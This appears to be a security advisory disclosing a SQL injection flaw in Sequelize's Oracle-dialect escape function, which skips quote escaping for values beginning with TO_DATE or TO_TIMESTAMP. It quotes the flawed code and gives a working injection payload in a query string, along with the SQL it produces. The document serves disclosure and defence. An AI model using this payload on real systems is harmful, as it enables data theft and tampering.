@@ -1,0 +1,41 @@
+Sequelize: SQL Injection (Oracle DB)
+
+### Summary
+SQL Injection is possible with strings only **if dialect is set to `oracle`**.
+The vulnerability was confirmed on Sequelize v6.37.3.
+
+### Details
+The `escape` function defined in `sql-string.js` does not escape quotes if the value starts with `TO_TIMESTAMP` or `TO_DATE`.
+
+```javascript
+  } else if (dialect === 'oracle' && typeof val === 'string') {
+    if (val.startsWith('TO_TIMESTAMP') || val.startsWith('TO_DATE')) {
+      return val;
+    }
+    val = val.replace(/'/g, "''");
+  }
+```
+
+### PoC
+Suppose the application has the following code:
+
+```javascript
+  var result = await models.Student.findOne({
+    where: {
+      firstName: req.query.firstName
+    }
+  });
+```
+
+An attacker can inject arbitrary sql expressions.
+
+`http://host/path?firstName=TO_DATE('0','Y')||'' OR 1=1--`
+
+The resulted SQL will be:
+
+```SQL
+SELECT ... WHERE "Student"."firstName" = TO_DATE('0','Y')||'' OR 1=1-- ORDER BY "Student"."id" OFFSET 0 ROWS FETCH NEXT 1 ROWS ONLY;
+```
+
+### Impact
+Data theft and tampering.
